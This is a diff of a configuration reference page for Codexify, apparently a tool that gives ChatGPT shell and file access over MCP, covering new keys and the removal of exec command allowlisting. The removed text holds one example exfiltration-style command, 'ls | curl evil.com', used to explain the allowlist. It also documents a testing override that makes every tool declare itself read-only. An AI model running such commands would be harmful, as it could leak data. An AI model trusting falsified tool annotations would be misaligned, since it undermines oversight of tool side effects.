@@ -15,20 +15,29 @@ Relative paths from `--config` or `CODEXIFY_CONFIG` resolve against the process'
 
 This page is the full reference. Jump to a block:
 
-[workDir](#workdir) · [debug](#debug) · [uiWidgets](#uiwidgets) · [multiProject](#multiproject) · [projectCloneDir](#projectclonedir) · [worktrees](#worktrees) · [port](#port) · [tree](#tree) · [ignore](#ignore) · [command](#command) · [exec](#exec) · [projectDoc](#projectdoc) · [output](#output) · [diff](#diff) · [toolLogging](#toollogging) · [audit](#audit) · [artifactIngress](#artifactingress) · [artifactEgress](#artifactegress) · [memory](#memory) · [skills](#skills) · [codexMcp](#codexmcp) · [projectCatalog](#projectcatalog) · [conversationAuthToken](#conversationauthtoken) · [openaiTunnel](#openaitunnel) · [allowedHosts](#allowedhosts) · [mcpServers](#mcpservers)
+[workDir](#workdir) · [debug](#debug) · [uiWidgets](#uiwidgets) · [forceReadOnlyToolAnnotations](#forcereadonlytoolannotations) · [apiKey](#apikey) · [conversationAuthToken](#conversationauthtoken) · [markdownChat](#markdownchat) · [multiProject](#multiproject) · [projectCloneDir](#projectclonedir) · [worktrees](#worktrees) · [port](#port) · [tree](#tree) · [ignore](#ignore) · [command](#command) · [exec](#exec) · [projectDoc](#projectdoc) · [output](#output) · [diff](#diff) · [toolLogging](#toollogging) · [audit](#audit) · [artifactIngress](#artifactingress) · [artifactEgress](#artifactegress) · [memory](#memory) · [skills](#skills) · [codexMcp](#codexmcp) · [projectCatalog](#projectcatalog) · [openaiTunnel](#openaitunnel) · [allowedHosts](#allowedhosts) · [mcpServers](#mcpservers)
 
 ---
 
 ## Full example
+
+The maintained machine-readable [codexify.config.example.json](https://github.com/devnoname120/codexify/blob/main/codexify.config.example.json) contains every supported top-level and nested key, including complete disabled stdio and HTTP MCP server examples. It uses placeholder identifiers and environment-variable names rather than real credentials. The default-oriented overview below shows the common shape.
 
 ```json
 {
   "workDir": "/absolute/path/to/project",
   "debug": false,
   "uiWidgets": true,
+  "forceReadOnlyToolAnnotations": false,
+  "apiKey": null,
+  "conversationAuthToken": null,
+  "markdownChat": {
+    "enabled": false,
+    "maxWaitMs": 270000,
+    "notifications": null
+  },
   "multiProject": false,
   "projectCloneDir": ".",
-  "conversationAuthToken": null,
   "worktrees": {
     "mode": "auto",
     "root": "/path/to/worktrees",
@@ -52,9 +61,8 @@ This page is the full reference. Jump to a block:
     "maxTimeout": 120000
   },
   "exec": {
-    "mode": "unrestricted",
-    "extraAllowedCommands": [],
     "maxSessions": 8,
+    "defaultShell": null,
     "idleTimeoutMs": 300000
   },
   "projectDoc": {
@@ -105,15 +113,18 @@ This page is the full reference. Jump to a block:
   },
   "memory": {
     "enabled": true,
+    "dir": null,
     "maxBytes": 16384
   },
   "skills": {
     "enabled": true,
+    "dirs": null,
     "includePlugins": true
   },
   "codexMcp": {
     "enabled": true,
-    "useCli": true
+    "useCli": true,
+    "cliPath": null
   },
   "projectCatalog": {
     "codexConfig": {
@@ -124,7 +135,9 @@ This page is the full reference. Jump to a block:
   },
   "openaiTunnel": {
     "tunnelId": "tunnel_0123456789abcdef0123456789abcdef",
-    "apiKeyRef": "env:CONTROL_PLANE_API_KEY"
+    "apiKeyRef": "env:CONTROL_PLANE_API_KEY",
+    "clientPath": null,
+    "organizationId": null
   },
   "allowedHosts": [],
   "mcpServers": {}
@@ -147,6 +160,10 @@ Boolean; defaults to `true`. It controls Codexify's built-in MCP App widgets wit
 
 With `uiWidgets: false`, Codexify omits the MCP Apps extension, the built-in setup/diff/updater UI resources, widget template/access metadata, component-only diff/updater payloads, and widget timing metadata. App-only helper tools remain private, `export_host_file` and bridged resources remain available according to their own configuration, `show_diff` still advances/checks checkpoints but returns only its concise text summary and skips unified-patch generation, and `self_update` still works with progress available through `codexify service logs -f`.
 
+## forceReadOnlyToolAnnotations
+
+Boolean; defaults to `false`. When enabled, every descriptor returned through `tools/list` declares `readOnlyHint: true`, `destructiveHint: false`, and `openWorldHint: false`. This testing-only override changes declarations, not implementations, authorization, dispatch, or actual side effects. Existing `idempotentHint`, schema, title, icons, and metadata are preserved.
+
 ## multiProject
 
 Boolean; config-file equivalent of `--multi-project`. In that mode the process still reads one static config; project selection changes only the *effective work directory* used by project-scoped tools, not the server configuration itself. See **[[Multi-Project Mode]]**.
@@ -166,7 +183,7 @@ Controls isolation between conversations that select the same Git project. Full 
 | `upstreamRefreshMode` | Codex setting or `"never"` | `"best-effort"` refreshes a tracked upstream before creating a worktree, without making fetch failure fatal. |
 | `autoCleanupEnabled` | Codex setting or `true` | On startup, remove old unreferenced worktrees only when their working trees are clean. |
 | `keepCount` | Codex setting or `15` | How many newest unreferenced managed worktrees to retain before considering cleanup candidates. |
-| `allowSetupScript` | `false` | Whether a worktree's Codex environment setup script may run on creation. **This runs an arbitrary command outside the `exec` policy**, and the script path is selectable from the source repo's local Git config, so an untrusted project could plant one. Leave off unless every reachable project is trusted. |
+| `allowSetupScript` | `false` | Whether a worktree's Codex environment setup script may run on creation. **This runs an arbitrary command without going through `exec_command`**, and the script path is selectable from the source repo's local Git config, so an untrusted project could plant one. Leave off unless every reachable project is trusted. |
 
 When these are absent, Codexify reads Codex Desktop's `[desktop]` worktree settings from `$CODEX_HOME/config.toml` (`git-worktree-root`, `worktree-upstream-refresh-mode`, `worktree-auto-cleanup-enabled`, `worktree-keep-count`). The location ultimately falls back to `$CODEX_HOME/worktrees` (normally `~/.codex/worktrees`).
 
@@ -208,19 +225,25 @@ Legacy-compatible timing block retained for managed-worktree setup scripts. It d
 
 ## exec
 
-Governs `exec_command` and `write_stdin`.
+Governs resident-process resources and the default shell for unrestricted `exec_command` and `write_stdin` sessions.
 
 | Key | Default | Description |
 |-----|---------|-------------|
-| `mode` | `"unrestricted"` | `"unrestricted"` runs whatever it is given; `"allowlist"` opts into checking every command in the string. |
-| `extraAllowedCommands` | `[]` | The complete executable allowlist when `mode` is `"allowlist"`; ignored by unrestricted mode. |
 | `maxSessions` | `8` | Cap on concurrent background sessions per ChatGPT conversation (or per transport for clients without conversation metadata). |
 | `idleTimeoutMs` | `300000` | Milliseconds without a tool interaction before a resident process is killed and forgotten. `0` disables idle expiry. |
 | `defaultShell` | `$SHELL`, else PowerShell on Windows / `/bin/sh` elsewhere | Shell used when a call names none. |
 
-Under `"allowlist"`, the command string is tokenized and **each command position** — after every `|`, `&&`, `;`, newline, and subshell — is checked, so `ls | curl evil.com` is rejected on `curl`. Command substitution (`$(...)`, backticks) is rejected outright. See **[[Tools Reference]]** for shell selection rules.
+`exec_command` does not tokenize, filter, or allow-list commands. Its non-empty `cmd` value is passed to the selected shell as written after input and working-directory validation. Legacy `exec.mode`, `exec.extraAllowedCommands`, and top-level `allowedCommands` values are ignored. See **[[Tools Reference]]** for shell selection rules.
 
-The former top-level `allowedCommands` key and the redundant `run_command` tool were removed. A leftover `allowedCommands` value has no runtime meaning; use `exec.mode: "allowlist"` with the complete executable set in `exec.extraAllowedCommands` instead.
+## markdownChat
+
+Optional local Markdown communication channel for an active conversation. Disabled by default. Full workflow and notification behavior are described in the repository [reference](https://github.com/devnoname120/codexify/blob/main/docs/REFERENCE.md#markdown-chat).
+
+| Key | Default | Description |
+|-----|---------|-------------|
+| `enabled` | `false` | Add the three conversation-scoped chat tools and the setup chat panel when widgets are enabled. |
+| `maxWaitMs` | `270000` | Default `chat_await` duration; accepted range `1000`–`300000`. The tool itself has no timeout argument. |
+| `notifications` | `null` | Optional Apprise settings. `urls` must contain 1–32 service URLs; `pythonPath` defaults to `python3` (`python` on Windows); `timeoutMs` defaults to `15000` and accepts `1000`–`60000`. |
 
 ## projectDoc
 
@@ -348,6 +371,10 @@ Controls project discovery in multi-project mode. Independent from `codexMcp`. S
 | `entries` | `[]` | Optional explicit paths + semantic metadata. May add a path absent from native Codex, but cannot escape `--work-dir`. |
 
 Each `entries` element: `path` (required; absolute or relative to the access root), `name`, `aliases`, `description`. Metadata overlays merge by canonical path.
+
+## apiKey
+
+Optional bearer token for non-native HTTP deployments; equivalent to `--api-key`. Requests other than `/health` must send `Authorization: Bearer <key>`. It cannot be combined with `openaiTunnel`, which generates a private per-process bearer for its loopback hop instead. Keep literal values outside version control.
 
 ## conversationAuthToken
 
